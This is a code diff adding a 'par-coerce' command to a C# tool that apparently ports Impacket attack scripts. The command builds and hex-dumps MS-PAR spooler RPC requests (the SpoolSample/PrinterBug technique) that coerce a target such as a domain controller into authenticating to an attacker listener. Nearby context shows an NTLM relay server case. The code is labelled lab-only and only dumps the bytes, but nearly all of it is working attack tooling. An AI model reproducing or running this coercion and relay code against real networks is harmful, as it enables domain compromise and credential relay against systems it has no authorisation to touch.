@@ -1630,6 +1630,36 @@ switch (args[0])
         return 0;
     }
 
+    case "par-coerce":
+    {
+        // MS-PAR (par.py) async-spooler coercion requests — SpoolSample / async-PrinterBug.
+        // Offline: builds and hex-dumps the two NDR request bodies. LAB / OWNER-AUTHORISED ONLY.
+        if (args.Length < 3)
+        {
+            Console.Error.WriteLine("usage: par-coerce <target> <listener-unc>   e.g. par-coerce \\\\DC01 \\\\ATTACKER");
+            return 1;
+        }
+        string target = args[1];      // server to coerce, e.g. \\DC01
+        string listener = args[2];    // UNC callback the target authenticates to, e.g. \\ATTACKER
+
+        Console.WriteLine("=== MS-PAR async-spooler coercion (lab/owner-authorised detection research) ===");
+        Console.WriteLine($"!!! This shape coerces {target} to authenticate to {listener} — LAB ONLY, do not run against un-authorised hosts.");
+        Console.WriteLine($"MS-PAR interface {Par.Interface.Uuid} v{Par.Interface.VersionMajor}.{Par.Interface.VersionMinor} (ncacn_ip_tcp via EPM:135, or \\pipe\\spoolss)");
+        Console.WriteLine();
+
+        byte[] open = Par.BuildAsyncOpenPrinterRequest(target, listener);
+        Console.WriteLine($"-- RpcAsyncOpenPrinter (opnum {Par.OpnumRpcAsyncOpenPrinter}), pPrinterName={target}, client={listener} --");
+        Console.WriteLine(Hex.Dump(open));
+
+        // dummy 20-byte handle for the offline dump; the live flow uses the OpenPrinter response handle.
+        byte[] demoHandle = new byte[20];
+        byte[] trig = Par.BuildRemoteFindFirstPrinterChangeNotificationExRequest(
+            demoHandle, Par.PrinterChangeAddJob, listener);
+        Console.WriteLine($"-- RemoteFindFirstPrinterChangeNotificationEx (opnum {Par.OpnumRemoteFindFirstPrinterChangeNotificationEx}), pszLocalMachine={listener} --");
+        Console.WriteLine(Hex.Dump(trig));
+        return 0;
+    }
+
     case "ntlmrelayx":
     {
         // ntlmrelayx.py (SMB->SMB relay core): an SMB2 server that relays a victim's NTLM
